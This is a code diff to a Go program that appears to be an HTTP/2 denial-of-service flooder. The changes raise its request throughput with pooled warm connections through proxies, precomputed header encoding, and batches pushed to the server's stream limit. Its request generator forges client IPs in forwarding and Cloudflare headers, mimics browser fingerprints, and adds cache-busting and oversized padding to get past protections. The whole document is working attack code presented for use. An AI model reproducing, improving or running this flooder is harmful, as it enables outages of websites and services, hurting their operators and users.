@@ -10,7 +10,7 @@ import (
 	"flag"
 	"fmt"
 	"io"
-	"math/rand"
+	"math/rand/v2"
 	"net"
 	"net/url"
 	"os"
@@ -43,7 +43,7 @@ const (
 	DialTimeout = 2 * time.Second
 	MaxRetries  = 2
 
-	MaxPendingQueue = BatchSize * 3
+	MaxPendingQueue = 200
 	DrainBufSize    = 16384
 
 	OurInitialWindow int64 = 6291456
@@ -51,28 +51,22 @@ const (
 
 	InitialBatchTarget = 2
 	SettingsWaitMs     = 50
-	MaxInFlightTrack   = 2000
+	MaxInFlightTrack   = 512
 	H1PipelineDepth    = 10
 	RefusedChBufSize   = 1024
 	RSTCalmBatchesThr  = 10
+	FastJumpCalmThr    = 5
+	PoolSize           = 100
+	MaxBatchCap        = 256
 )
 
 var errConnClose = fmt.Errorf("connection close")
 
 var (
-	globalRandMu sync.Mutex
-	globalRand   = rand.New(rand.NewSource(time.Now().UnixNano()))
+	rpsSent  atomic.Int64
+	rpsDone  atomic.Int64
+	connPool chan *H2Conn
 )
-
-func globalIntn(n int) int {
-	if n <= 0 {
-		return 0
-	}
-	globalRandMu.Lock()
-	v := globalRand.Intn(n)
-	globalRandMu.Unlock()
-	return v
-}
 
 var greaseSettingsIDs = []uint16{
 	0x0A0A, 0x1A1A, 0x2A2A, 0x3A3A, 0x4A4A, 0x5A5A,
@@ -81,7 +75,7 @@ var greaseSettingsIDs = []uint16{
 }
 
 func pickGreaseSettings() uint16 {
-	return greaseSettingsIDs[globalIntn(len(greaseSettingsIDs))]
+	return greaseSettingsIDs[rand.IntN(len(greaseSettingsIDs))]
 }
 
 type BPF struct {
@@ -258,15 +252,24 @@ var hpackStaticTable = [][2]string{
 	{"www-authenticate", ""},
 }
 
-var hpackStaticExact map[string]int
+type hpKey struct {
+	name, value string
+}
+
+var hpackStaticExact map[hpKey]int
 var hpackStaticName map[string]int
+
+var rstPoolStr string
+var fakeIPPool []string
+var huffPrecomputed map[string][]byte
 
 func init() {
 	runtime.GOMAXPROCS(runtime.NumCPU())
-	hpackStaticExact = make(map[string]int, len(hpackStaticTable))
+
+	hpackStaticExact = make(map[hpKey]int, len(hpackStaticTable))
 	hpackStaticName = make(map[string]int, len(hpackStaticTable))
 	for i, e := range hpackStaticTable {
-		key := e[0] + "\x00" + e[1]
+		key := hpKey{e[0], e[1]}
 		if _, ok := hpackStaticExact[key]; !ok {
 			hpackStaticExact[key] = i + 1
 		}
@@ -274,10 +277,94 @@ func init() {
 			hpackStaticName[e[0]] = i + 1
 		}
 	}
+
 	now := time.Now()
 	cachedIMSSince = make([]string, 365)
 	for i := 1; i <= 365; i++ {
 		cachedIMSSince[i-1] = now.AddDate(0, 0, -i).Format(time.RFC1123)
+	}
+
+	initRSTPool()
+	initFakeIPPool()
+	initHuffCache()
+}
+
+func initRSTPool() {
+	const poolLen = 1 << 16
+	const chars = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789"
+	r := rand.New(rand.NewPCG(0x1234, 0x5678))
+	b := make([]byte, poolLen)
+	for i := range b {
+		b[i] = chars[r.IntN(len(chars))]
+	}
+	rstPoolStr = string(b)
+}
+
+func initFakeIPPool() {
+	const poolSize = 256
+	r := rand.New(rand.NewPCG(0x9abc, 0xdef0))
+	fakeIPPool = make([]string, poolSize)
+	for i := range fakeIPPool {
+		fakeIPPool[i] = generateFakeIP(r)
+	}
+}
+
+func generateFakeIP(rng *rand.Rand) string {
+	var b [16]byte
+	n := 0
+	for i := 0; i < 4; i++ {
+		if i > 0 {
+			b[n] = '.'
+			n++
+		}
+		v := rng.IntN(256)
+		if v >= 100 {
+			b[n] = byte('0' + v/100)
+			n++
+			b[n] = byte('0' + (v/10)%10)
+			n++
+			b[n] = byte('0' + v%10)
+			n++
+		} else if v >= 10 {
+			b[n] = byte('0' + v/10)
+			n++
+			b[n] = byte('0' + v%10)
+			n++
+		} else {
+			b[n] = byte('0' + v)
+			n++
+		}
+	}
+	return string(b[:n])
+}
+
+func initHuffCache() {
+	huffPrecomputed = make(map[string][]byte, 64)
+	for _, p := range PFS {
+		vals := []string{p.UA, p.Accept, p.Lang, p.Encoding, p.SecChUa, p.SecChUaMov, p.SecChUaPlat, p.SecChUaFullVersionList, p.DNT}
+		for _, v := range vals {
+			if v != "" {
+				if _, ok := huffPrecomputed[v]; !ok {
+					huffPrecomputed[v] = huffmanEncode(v)
+				}
+			}
+		}
+	}
+	extra := []string{
+		"no-cache", "no-store", "max-age=0", "must-revalidate",
+		"bytes=0-", "trailers",
+		"gzip, deflate, br, zstd", "gzip, deflate, br", "gzip, deflate", "gzip", "br", "identity",
+		"no-cors", "cors", "navigate", "empty", "document",
+		"?0", "?1", "same-origin", "cross-site", "none",
+		"Windows", "macOS", "Android",
+		"cloudflare",
+		"GET", "HEAD",
+		"/",
+	}
+	for _, v := range extra {
+		if _, ok := huffPrecomputed[v]; !ok {
+			huffPrecomputed[v] = huffmanEncode(v)
+		}
 	}
 }
 
@@ -332,45 +419,34 @@ func pickProxy(rng *rand.Rand) *url.URL {
 	if len(proxyPool) == 0 {
 		return nil
 	}
-	return proxyPool[rng.Intn(len(proxyPool))]
+	return proxyPool[rng.IntN(len(proxyPool))]
+}
+
+func pickProxyGlobal() *url.URL {
+	if len(proxyPool) == 0 {
+		return nil
+	}
+	return proxyPool[rand.IntN(len(proxyPool))]
 }
 
 func RST(rng *rand.Rand, length int) string {
-	const chars = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789"
-	b := make([]byte, length)
-	for i := range b {
-		b[i] = chars[rng.Intn(len(chars))]
+	if length <= 0 {
+		return ""
 	}
-	return string(b)
+	if length >= len(rstPoolStr) {
+		const chars = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789"
+		b := make([]byte, length)
+		for i := range b {
+			b[i] = chars[rng.IntN(len(chars))]
+		}
+		return string(b)
+	}
+	off := rng.IntN(len(rstPoolStr) - length)
+	return rstPoolStr[off : off+length]
 }
 
 func fakeIP(rng *rand.Rand) string {
-	var b [16]byte
-	n := 0
-	for i := 0; i < 4; i++ {
-		if i > 0 {
-			b[n] = '.'
-			n++
-		}
-		v := rng.Intn(256)
-		if v >= 100 {
-			b[n] = byte('0' + v/100)
-			n++
-			b[n] = byte('0' + (v/10)%10)
-			n++
-			b[n] = byte('0' + v%10)
-			n++
-		} else if v >= 10 {
-			b[n] = byte('0' + v/10)
-			n++
-			b[n] = byte('0' + v%10)
-			n++
-		} else {
-			b[n] = byte('0' + v)
-			n++
-		}
-	}
-	return string(b[:n])
+	return fakeIPPool[rng.IntN(len(fakeIPPool))]
 }
 
 type huffCode struct {
@@ -468,16 +544,21 @@ func huffmanEncode(s string) []byte {
 }
 
 type HpackEncoder struct {
-	dyn                    [][2]string
+	dynBuf                 [][2]string
+	dynHead                int
 	dynSize                int
-	maxSize                int
-	pendingTableSizeUpdate bool
+	maxSize                atomic.Int32
+	pendingTableSizeUpdate atomic.Bool
+	dynExact               map[hpKey]int
 }
 
 func NewHpackEncoder() *HpackEncoder {
-	return &HpackEncoder{
-		maxSize: 4096,
+	e := &HpackEncoder{
+		dynBuf:   make([][2]string, 0, 128),
+		dynExact: make(map[hpKey]int, 64),
 	}
+	e.maxSize.Store(4096)
+	return e
 }
 
 func encodeVarInt(v int, buf *bytes.Buffer) {
@@ -489,6 +570,19 @@ func encodeVarInt(v int, buf *bytes.Buffer) {
 }
 
 func (e *HpackEncoder) encodeString(s string, buf *bytes.Buffer) {
+	if pre, ok := huffPrecomputed[s]; ok {
+		if len(pre) < len(s) {
+			length := len(pre)
+			if length < 127 {
+				buf.WriteByte(0x80 | byte(length))
+			} else {
+				buf.WriteByte(0xFF)
+				encodeVarInt(length-127, buf)
+			}
+			buf.Write(pre)
+			return
+		}
+	}
 	huff := huffmanEncode(s)
 	if len(huff) < len(s) {
 		length := len(huff)
@@ -512,26 +606,24 @@ func (e *HpackEncoder) encodeString(s string, buf *bytes.Buffer) {
 }
 
 func (e *HpackEncoder) findDynExact(name, value string) int {
-	for i, entry := range e.dyn {
-		if entry[0] == name && entry[1] == value {
-			return 62 + i
-		}
+	p, ok := e.dynExact[hpKey{name, value}]
+	if !ok || p < e.dynHead {
+		return 0
 	}
-	return 0
+	return 61 + len(e.dynBuf) - p
 }
 
 func (e *HpackEncoder) findDynName(name string) int {
-	for i, entry := range e.dyn {
-		if entry[0] == name {
-			return 62 + i
+	for i := len(e.dynBuf) - 1; i >= e.dynHead; i-- {
+		if e.dynBuf[i][0] == name {
+			return 61 + len(e.dynBuf) - i
 		}
 	}
 	return 0
 }
 
 func (e *HpackEncoder) findStaticExact(name, value string) int {
-	key := name + "\x00" + value
-	return hpackStaticExact[key]
+	return hpackStaticExact[hpKey{name, value}]
 }
 
 func (e *HpackEncoder) findStaticName(name string) int {
@@ -539,24 +631,39 @@ func (e *HpackEncoder) findStaticName(name string) int {
 }
 
 func (e *HpackEncoder) addDyn(name, value string) {
-	if e.maxSize <= 0 {
+	maxSize := int(e.maxSize.Load())
+	if maxSize <= 0 {
 		return
 	}
 	sz := len(name) + len(value) + 32
-	if sz > e.maxSize {
+	if sz > maxSize {
 		return
 	}
-	for e.dynSize+sz > e.maxSize && len(e.dyn) > 0 {
-		last := e.dyn[len(e.dyn)-1]
-		e.dynSize -= len(last[0]) + len(last[1]) + 32
-		e.dyn = e.dyn[:len(e.dyn)-1]
+	for e.dynSize+sz > maxSize && e.dynHead < len(e.dynBuf) {
+		old := e.dynBuf[e.dynHead]
+		oldKey := hpKey{old[0], old[1]}
+		if idx, ok := e.dynExact[oldKey]; ok && idx == e.dynHead {
+			delete(e.dynExact, oldKey)
+		}
+		e.dynHead++
+		e.dynSize -= len(old[0]) + len(old[1]) + 32
 	}
-	e.dyn = append([][2]string{{name, value}}, e.dyn...)
+	if len(e.dynBuf) >= 256 && e.dynHead > 0 {
+		n := copy(e.dynBuf, e.dynBuf[e.dynHead:])
+		e.dynBuf = e.dynBuf[:n]
+		e.dynHead = 0
+		e.dynExact = make(map[hpKey]int, n)
+		for i := 0; i < n; i++ {
+			e.dynExact[hpKey{e.dynBuf[i][0], e.dynBuf[i][1]}] = i
+		}
+	}
+	e.dynBuf = append(e.dynBuf, [2]string{name, value})
+	e.dynExact[hpKey{name, value}] = len(e.dynBuf) - 1
 	e.dynSize += sz
 }
 
 func (e *HpackEncoder) shouldIndex(name, value string) bool {
-	if e.maxSize <= 0 {
+	if e.maxSize.Load() <= 0 {
 		return false
 	}
 	switch name {
@@ -577,17 +684,16 @@ func (e *HpackEncoder) shouldNeverIndex(name string) bool {
 }
 
 func (e *HpackEncoder) emitTableSizeUpdate(buf *bytes.Buffer) {
-	if !e.pendingTableSizeUpdate {
+	if !e.pendingTableSizeUpdate.Swap(false) {
 		return
 	}
-	size := e.maxSize
+	size := int(e.maxSize.Load())
 	if size < 31 {
 		buf.WriteByte(0x20 | byte(size))
 	} else {
 		buf.WriteByte(0x3F)
 		encodeVarInt(size-31, buf)
 	}
-	e.pendingTableSizeUpdate = false
 }
 
 func encodeIndexed(idx int, buf *bytes.Buffer) {
@@ -1011,7 +1117,7 @@ func dialTLSWithRetry(ctx context.Context, host string, alpn []string, maxAttemp
 			if ctx.Err() != nil {
 				break
 			}
-			p := proxyPool[globalIntn(len(proxyPool))]
+			p := proxyPool[rand.IntN(len(proxyPool))]
 			c, err := dialTLS(ctx, host, alpn, p)
 			if err == nil {
 				return c, nil
@@ -1240,7 +1346,7 @@ func PHR(host, path string) supportedHeaders {
 		"cf-connecting-ip",
 		"true-client-ip",
 	}
-	rng := rand.New(rand.NewSource(time.Now().UnixNano()))
+	rng := newWorkerRng()
 	fake := fakeIP(rng)
 	var result supportedHeaders
 	for _, h := range names {
@@ -1251,7 +1357,7 @@ func PHR(host, path string) supportedHeaders {
 		case "x-forwarded-host":
 			v = host
 		case "x-request-id":
-			v = strconv.FormatInt(rng.Int63(), 16)
+			v = strconv.FormatInt(int64(rng.Uint64()>>1), 16)
 		case "cdn-loop":
 			v = "cloudflare"
 		case "cf-connecting-ip", "true-client-ip":
@@ -1581,6 +1687,7 @@ func (c *H2Conn) nextStreamID() (uint32, bool) {
 }
 
 func (c *H2Conn) signalStreamDone() {
+	rpsDone.Add(1)
 	for {
 		cur := atomic.LoadInt32(&c.activeStreams)
 		if cur <= 0 {
@@ -1626,8 +1733,15 @@ func (c *H2Conn) getAdaptiveBatch() int {
 	if v < 1 {
 		v = 1
 	}
-	if v > BatchSize {
-		v = BatchSize
+	maxC := int(atomic.LoadUint32(&c.maxConcurrentStreams))
+	if maxC <= 0 {
+		maxC = 100
+	}
+	if maxC > MaxBatchCap {
+		maxC = MaxBatchCap
+	}
+	if v > maxC {
+		v = maxC
 	}
 	return v
 }
@@ -1652,13 +1766,39 @@ func (c *H2Conn) raiseAdaptiveBatch(step int32) {
 	for {
 		cur := atomic.LoadInt32(&c.adaptiveBatch)
 		next := cur + step
-		if next > BatchSize {
-			next = BatchSize
+		maxC := int(atomic.LoadUint32(&c.maxConcurrentStreams))
+		if maxC <= 0 {
+			maxC = 100
+		}
+		if maxC > MaxBatchCap {
+			maxC = MaxBatchCap
+		}
+		if next > int32(maxC) {
+			next = int32(maxC)
 		}
 		if next == cur {
 			return
 		}
 		if atomic.CompareAndSwapInt32(&c.adaptiveBatch, cur, next) {
+			return
+		}
+	}
+}
+
+func (c *H2Conn) jumpAdaptiveBatch() {
+	maxC := int(atomic.LoadUint32(&c.maxConcurrentStreams))
+	if maxC <= 0 {
+		maxC = 100
+	}
+	if maxC > MaxBatchCap {
+		maxC = MaxBatchCap
+	}
+	for {
+		cur := atomic.LoadInt32(&c.adaptiveBatch)
+		if int(cur) >= maxC {
+			return
+		}
+		if atomic.CompareAndSwapInt32(&c.adaptiveBatch, cur, int32(maxC)) {
 			return
 		}
 	}
@@ -1806,9 +1946,9 @@ func (c *H2Conn) drain(ctx context.Context) {
 						val := binary.BigEndian.Uint32(payload[i+2 : i+6])
 						switch id {
 						case 0x01:
-							if val > 0 && int(val) < c.encoder.maxSize {
-								c.encoder.maxSize = int(val)
-								c.encoder.pendingTableSizeUpdate = true
+							if val > 0 && int(val) < int(c.encoder.maxSize.Load()) {
+								c.encoder.maxSize.Store(int32(val))
+								c.encoder.pendingTableSizeUpdate.Store(true)
 							}
 						case 0x03:
 							if val > 0 && val <= 10000 {
@@ -1900,7 +2040,6 @@ func (c *H2Conn) writeRaw(data []byte) error {
 	c.writeMu.Lock()
 	c.tlsConn.SetWriteDeadline(time.Now().Add(5 * time.Second))
 	_, err := c.tlsConn.Write(data)
-	c.tlsConn.SetWriteDeadline(time.Time{})
 	c.writeMu.Unlock()
 	if err != nil {
 		c.close()
@@ -1912,24 +2051,7 @@ func pick(rng *rand.Rand, s []string) string {
 	if len(s) == 0 {
 		return ""
 	}
-	return s[rng.Intn(len(s))]
-}
-
-func dedupHeaders(h []headerItem) []headerItem {
-	result := make([]headerItem, 0, len(h))
-	seen := make(map[string]struct{}, len(h))
-	for _, item := range h {
-		if strings.HasPrefix(item.name, ":") {
-			result = append(result, item)
-			continue
-		}
-		if _, ok := seen[item.name]; ok {
-			continue
-		}
-		seen[item.name] = struct{}{}
-		result = append(result, item)
-	}
-	return result
+	return s[rng.IntN(len(s))]
 }
 
 func generateRequest(rng *rand.Rand, host, path string, cfg probeConfig, maxHeaderList uint32) []headerItem {
@@ -1937,14 +2059,14 @@ func generateRequest(rng *rand.Rand, host, path string, cfg probeConfig, maxHead
 	if len(profiles) == 0 {
 		profiles = PFS
 	}
-	prof := profiles[rng.Intn(len(profiles))]
+	prof := profiles[rng.IntN(len(profiles))]
 
 	isFirefox := prof.IsFirefox
 	ua := prof.UA
 
 	enc := prof.Encoding
 	if len(cfg.ValidEncodings) > 0 && !contains(cfg.ValidEncodings, enc) {
-		enc = cfg.ValidEncodings[rng.Intn(len(cfg.ValidEncodings))]
+		enc = cfg.ValidEncodings[rng.IntN(len(cfg.ValidEncodings))]
 	}
 
 	cc := pick(rng, cfg.ValidCache)
@@ -1953,7 +2075,7 @@ func generateRequest(rng *rand.Rand, host, path string, cfg probeConfig, maxHead
 	}
 
 	var secFetchMode, secFetchDest, secFetchUser string
-	switch rng.Intn(10) {
+	switch rng.IntN(10) {
 	case 0, 1, 2, 3, 4:
 		secFetchMode = "no-cors"
 		secFetchDest = "empty"
@@ -1982,13 +2104,13 @@ func generateRequest(rng *rand.Rand, host, path string, cfg probeConfig, maxHead
 		}
 	}
 	if len(validPairs) > 0 {
-		pair = validPairs[rng.Intn(len(validPairs))]
+		pair = validPairs[rng.IntN(len(validPairs))]
 	}
 	origin := pair.Origin
 	referer := pair.Referer
 
 	final := path
-	if rng.Intn(4) == 0 {
+	if rng.IntN(4) == 0 {
 		if strings.HasSuffix(final, "/") {
 			final += "/"
 		} else {
@@ -1997,32 +2119,33 @@ func generateRequest(rng *rand.Rand, host, path string, cfg probeConfig, maxHead
 	}
 
 	var q strings.Builder
-	n := 1 + rng.Intn(2)
+	q.Grow(128)
+	n := 1 + rng.IntN(2)
 	for i := 0; i < n; i++ {
 		if i > 0 {
 			q.WriteByte('&')
 		}
-		key := CBP[rng.Intn(len(CBP))]
-		val := strconv.FormatInt(rng.Int63(), 10)
+		key := CBP[rng.IntN(len(CBP))]
+		val := strconv.FormatInt(int64(rng.Uint64()>>1), 10)
 		q.WriteString(key)
 		q.WriteByte('=')
 		q.WriteString(val)
 	}
 
-	if cfg.MaxPath > 0 && rng.Intn(2) == 0 {
+	if cfg.MaxPath > 0 && rng.IntN(2) == 0 {
 		currentLen := len(final) + 1 + q.Len() + len("&big=")
 		if cfg.MaxPath > currentLen+64 {
 			maxPad := cfg.MaxPath - currentLen
-			padSize := 64 + rng.Intn(maxPad-64)
+			padSize := 64 + rng.IntN(maxPad-64)
 			q.WriteString("&big=")
 			q.WriteString(RST(rng, padSize))
 		}
-	} else if rng.Intn(100) < 40 {
+	} else if rng.IntN(100) < 40 {
 		q.WriteString("&big=")
-		q.WriteString(RST(rng, 10+rng.Intn(21)))
+		q.WriteString(RST(rng, 10+rng.IntN(21)))
 	}
 
-	if rng.Intn(10) == 0 {
+	if rng.IntN(10) == 0 {
 		q.WriteByte('&')
 		q.WriteString(RST(rng, 8))
 		q.WriteByte('=')
@@ -2048,32 +2171,32 @@ func generateRequest(rng *rand.Rand, host, path string, cfg probeConfig, maxHead
 		}
 	}
 
-	var h []headerItem
+	h := make([]headerItem, 0, 32)
 
 	if isFirefox {
-		h = []headerItem{
-			{":method", "GET"},
-			{":path", final},
-			{":authority", host},
-			{":scheme", "https"},
-		}
-		h = append(h, headerItem{"user-agent", ua})
-		h = append(h, headerItem{"accept", prof.Accept})
-		h = append(h, headerItem{"accept-language", prof.Lang})
-		h = append(h, headerItem{"accept-encoding", enc})
-		h = append(h, headerItem{"sec-fetch-dest", secFetchDest})
-		h = append(h, headerItem{"sec-fetch-mode", secFetchMode})
-		h = append(h, headerItem{"sec-fetch-site", secFetchSite})
+		h = append(h,
+			headerItem{":method", "GET"},
+			headerItem{":path", final},
+			headerItem{":authority", host},
+			headerItem{":scheme", "https"},
+			headerItem{"user-agent", ua},
+			headerItem{"accept", prof.Accept},
+			headerItem{"accept-language", prof.Lang},
+			headerItem{"accept-encoding", enc},
+			headerItem{"sec-fetch-dest", secFetchDest},
+			headerItem{"sec-fetch-mode", secFetchMode},
+			headerItem{"sec-fetch-site", secFetchSite},
+		)
 		if secFetchUser != "" {
 			h = append(h, headerItem{"sec-fetch-user", secFetchUser})
 		}
 	} else {
-		h = []headerItem{
-			{":method", "GET"},
-			{":authority", host},
-			{":scheme", "https"},
-			{":path", final},
-		}
+		h = append(h,
+			headerItem{":method", "GET"},
+			headerItem{":authority", host},
+			headerItem{":scheme", "https"},
+			headerItem{":path", final},
+		)
 		if prof.SecChUa != "" {
 			h = append(h,
 				headerItem{"sec-ch-ua", prof.SecChUa},
@@ -2084,22 +2207,26 @@ func generateRequest(rng *rand.Rand, host, path string, cfg probeConfig, maxHead
 				h = append(h, headerItem{"sec-ch-ua-full-version-list", prof.SecChUaFullVersionList})
 			}
 		}
-		h = append(h, headerItem{"user-agent", ua})
-		h = append(h, headerItem{"accept", prof.Accept})
-		h = append(h, headerItem{"sec-fetch-site", secFetchSite})
-		h = append(h, headerItem{"sec-fetch-mode", secFetchMode})
+		h = append(h,
+			headerItem{"user-agent", ua},
+			headerItem{"accept", prof.Accept},
+			headerItem{"sec-fetch-site", secFetchSite},
+			headerItem{"sec-fetch-mode", secFetchMode},
+		)
 		if secFetchUser != "" {
 			h = append(h, headerItem{"sec-fetch-user", secFetchUser})
 		}
-		h = append(h, headerItem{"sec-fetch-dest", secFetchDest})
-		h = append(h, headerItem{"accept-encoding", enc})
-		h = append(h, headerItem{"accept-language", prof.Lang})
+		h = append(h,
+			headerItem{"sec-fetch-dest", secFetchDest},
+			headerItem{"accept-encoding", enc},
+			headerItem{"accept-language", prof.Lang},
+		)
 	}
 
 	h = append(h, headerItem{"cache-control", cc})
 
-	if rng.Intn(3) == 0 {
-		h = append(h, headerItem{"if-modified-since", cachedIMSSince[rng.Intn(len(cachedIMSSince))]})
+	if rng.IntN(3) == 0 {
+		h = append(h, headerItem{"if-modified-since", cachedIMSSince[rng.IntN(len(cachedIMSSince))]})
 	}
 
 	h = append(h, headerItem{"range", "bytes=0-"})
@@ -2122,37 +2249,37 @@ func generateRequest(rng *rand.Rand, host, path string, cfg probeConfig, maxHead
 		h = append(h, headerItem{"access-control-request-method", "GET"})
 	}
 
-	if cfg.Supported.OriginalURL && rng.Intn(3) == 0 {
+	if cfg.Supported.OriginalURL && rng.IntN(3) == 0 {
 		h = append(h, headerItem{"x-original-url", "/" + RST(rng, 8)})
 	}
-	if cfg.Supported.ForwardedHost && rng.Intn(3) == 0 {
+	if cfg.Supported.ForwardedHost && rng.IntN(3) == 0 {
 		h = append(h, headerItem{"x-forwarded-host", host})
 	}
-	if cfg.Supported.RequestID && rng.Intn(3) == 0 {
-		h = append(h, headerItem{"x-request-id", strconv.FormatInt(rng.Int63(), 16)})
+	if cfg.Supported.RequestID && rng.IntN(3) == 0 {
+		h = append(h, headerItem{"x-request-id", strconv.FormatInt(int64(rng.Uint64()>>1), 16)})
 	}
-	if cfg.Supported.CDNLoop && rng.Intn(4) == 0 {
+	if cfg.Supported.CDNLoop && rng.IntN(4) == 0 {
 		h = append(h, headerItem{"cdn-loop", "cloudflare"})
 	}
-	if cfg.Supported.CFConnecting && rng.Intn(4) == 0 {
+	if cfg.Supported.CFConnecting && rng.IntN(4) == 0 {
 		h = append(h, headerItem{"cf-connecting-ip", fakeIP(rng)})
 	}
-	if cfg.Supported.TrueClientIP && rng.Intn(4) == 0 {
+	if cfg.Supported.TrueClientIP && rng.IntN(4) == 0 {
 		h = append(h, headerItem{"true-client-ip", fakeIP(rng)})
 	}
 
-	if rng.Intn(3) == 0 {
-		if rng.Intn(2) == 0 {
+	if rng.IntN(3) == 0 {
+		if rng.IntN(2) == 0 {
 			h = append(h, headerItem{"x-forwarded-for", fakeIP(rng)})
 		} else {
 			h = append(h, headerItem{"x-forwarded-for", fakeIP(rng) + ", " + fakeIP(rng)})
 		}
 	}
-	if rng.Intn(3) == 0 {
+	if rng.IntN(3) == 0 {
 		h = append(h, headerItem{"x-real-ip", fakeIP(rng)})
 	}
 
-	if cfg.MaxHeader > 0 && rng.Intn(3) == 0 {
+	if cfg.MaxHeader > 0 && rng.IntN(3) == 0 {
 		total := 0
 		for _, item := range h {
 			total += len(item.name) + len(item.value) + 32
@@ -2168,12 +2295,12 @@ func generateRequest(rng *rand.Rand, host, path string, cfg probeConfig, maxHead
 			}
 		}
 		if maxSize > 512 {
-			size := 512 + rng.Intn(maxSize-512)
+			size := 512 + rng.IntN(maxSize-512)
 			h = append(h, headerItem{"x-large-data", RST(rng, size)})
 		}
 	}
 
-	return dedupHeaders(h)
+	return h
 }
 
 type pendingReq struct {
@@ -2186,25 +2313,107 @@ func trimPending(pending []pendingReq) []pendingReq {
 	if len(pending) <= MaxPendingQueue {
 		return pending
 	}
-	result := make([]pendingReq, MaxPendingQueue)
-	copy(result, pending[len(pending)-MaxPendingQueue:])
-	return result
+	n := len(pending) - MaxPendingQueue
+	copy(pending, pending[n:])
+	return pending[:MaxPendingQueue]
 }
 
 var pbufPool = sync.Pool{
 	New: func() interface{} { return new(bytes.Buffer) },
 }
 
+var wireBufPool = sync.Pool{
+	New: func() interface{} { return bytes.NewBuffer(make([]byte, 0, 16384)) },
+}
+
+func newWorkerRng() *rand.Rand {
+	seed := uint64(time.Now().UnixNano())
+	seed2 := rand.Uint64()
+	return rand.New(rand.NewPCG(seed, seed2))
+}
+
+func initConnPool(ctx context.Context, host string, size int) {
+	connPool = make(chan *H2Conn, size)
+	for i := 0; i < size; i++ {
+		go poolFiller(ctx, host)
+	}
+}
+
+func poolFiller(ctx context.Context, host string) {
+	for ctx.Err() == nil {
+		if len(connPool) >= cap(connPool) {
+			select {
+			case <-ctx.Done():
+				return
+			case <-time.After(500 * time.Millisecond):
+				continue
+			}
+		}
+
+		conn := dialFreshConn(ctx, host)
+		if conn == nil {
+			select {
+			case <-ctx.Done():
+				return
+			case <-time.After(500 * time.Millisecond):
+				continue
+			}
+		}
+
+		select {
+		case connPool <- conn:
+		case <-ctx.Done():
+			conn.close()
+			conn.drainWG.Wait()
+			return
+		}
+	}
+}
+
+func dialFreshConn(ctx context.Context, host string) *H2Conn {
+	proxy := pickProxyGlobal()
+	conn, err := openH2Conn(ctx, host, proxy)
+	if err != nil {
+		return nil
+	}
+	conn.drainWG.Add(1)
+	go func() {
+		defer conn.drainWG.Done()
+		conn.drain(ctx)
+	}()
+	conn.waitSettings(ctx, SettingsWaitMs*time.Millisecond)
+	return conn
+}
+
+func getWarmConn(ctx context.Context, host string) *H2Conn {
+	if connPool != nil {
+		for {
+			select {
+			case c := <-connPool:
+				if !c.isClosed() && !c.hadGoaway() {
+					return c
+				}
+				c.close()
+				c.drainWG.Wait()
+			default:
+				return dialFreshConn(ctx, host)
+			}
+		}
+	}
+	return dialFreshConn(ctx, host)
+}
+
 func attackWorker(ctx context.Context, host, path string, cfg probeConfig, wg *sync.WaitGroup) {
 	defer wg.Done()
-	rng := rand.New(rand.NewSource(time.Now().UnixNano() + rand.Int63()))
+	rng := newWorkerRng()
 
-	var pending []pendingReq
+	pending := make([]pendingReq, 0, MaxPendingQueue)
+	batch := make([]pendingReq, 0, MaxBatchCap)
 
 	for ctx.Err() == nil {
-		conn, err := openH2Conn(ctx, host, pickProxy(rng))
-		if err != nil {
-			backoff := 500*time.Millisecond + time.Duration(rng.Intn(1000))*time.Millisecond
+		conn := getWarmConn(ctx, host)
+		if conn == nil {
+			backoff := 500*time.Millisecond + time.Duration(rng.IntN(1000))*time.Millisecond
 			select {
 			case <-ctx.Done():
 				return
@@ -2214,12 +2423,6 @@ func attackWorker(ctx context.Context, host, path string, cfg probeConfig, wg *s
 		}
 
 		disarm := closeOnCancel(ctx, conn.tlsConn)
-		drainCtx, drainCancel := context.WithCancel(ctx)
-		conn.drainWG.Add(1)
-		go func() {
-			defer conn.drainWG.Done()
-			conn.drain(drainCtx)
-		}()
 
 		gotSettings := conn.waitSettings(ctx, SettingsWaitMs*time.Millisecond)
 
@@ -2264,6 +2467,13 @@ func attackWorker(ctx context.Context, host, path string, cfg probeConfig, wg *s
 				}
 			}
 
+			if calmBatches >= FastJumpCalmThr &&
+				atomic.LoadInt32(&conn.rstCalmCount) == 0 &&
+				atomic.LoadInt32(&conn.rstRefusedCount) == 0 {
+				conn.jumpAdaptiveBatch()
+				calmBatches = 0
+			}
+
 			maxConc := int(atomic.LoadUint32(&conn.maxConcurrentStreams))
 			if maxConc <= 0 {
 				maxConc = 100
@@ -2277,7 +2487,7 @@ func attackWorker(ctx context.Context, host, path string, cfg probeConfig, wg *s
 				batchTarget = InitialBatchTarget
 			}
 
-			var batch []pendingReq
+			batch = batch[:0]
 			for len(pending) > 0 && len(batch) < batchTarget {
 				p := pending[0]
 				pending = pending[1:]
@@ -2313,7 +2523,8 @@ func attackWorker(ctx context.Context, host, path string, cfg probeConfig, wg *s
 				break connLoop
 			}
 
-			var wireBuf bytes.Buffer
+			wireBuf := wireBufPool.Get().(*bytes.Buffer)
+			wireBuf.Reset()
 			mfs := atomic.LoadUint32(&conn.maxFrameSize)
 			if mfs == 0 {
 				mfs = 16384
@@ -2333,7 +2544,7 @@ func attackWorker(ctx context.Context, host, path string, cfg probeConfig, wg *s
 				pbuf := pbufPool.Get().(*bytes.Buffer)
 				pbuf.Reset()
 				conn.encoder.EncodeHeaders(batch[i].headers, pbuf)
-				buildHeadersFrameSafe(sid, pbuf.Bytes(), &wireBuf, mfs)
+				buildHeadersFrameSafe(sid, pbuf.Bytes(), wireBuf, mfs)
 				if pbuf.Cap() <= 8192 {
 					pbufPool.Put(pbuf)
 				}
@@ -2342,12 +2553,19 @@ func attackWorker(ctx context.Context, host, path string, cfg probeConfig, wg *s
 			}
 
 			if written == 0 {
+				if wireBuf.Cap() <= 65536 {
+					wireBufPool.Put(wireBuf)
+				}
 				break connLoop
 			}
 
 			atomic.AddInt32(&conn.activeStreams, int32(written))
 
-			if err := conn.writeRaw(wireBuf.Bytes()); err != nil {
+			writeErr := conn.writeRaw(wireBuf.Bytes())
+			if wireBuf.Cap() <= 65536 {
+				wireBufPool.Put(wireBuf)
+			}
+			if writeErr != nil {
 				for i := 0; i < written; i++ {
 					conn.signalStreamDone()
 					if batch[i].tries < MaxRetries {
